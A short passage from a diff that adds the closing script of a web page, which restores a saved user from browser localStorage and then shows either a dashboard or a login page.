+    const saved = JSON.parse(localStorage.getItem("registered_user")||"null");
+    if(saved){ currentUser = saved; loadDashboardData(); showPage("dashboardPage"); }
+    else showPage("loginPage");
+  }
+};
+</script>
+</body>
+</html>
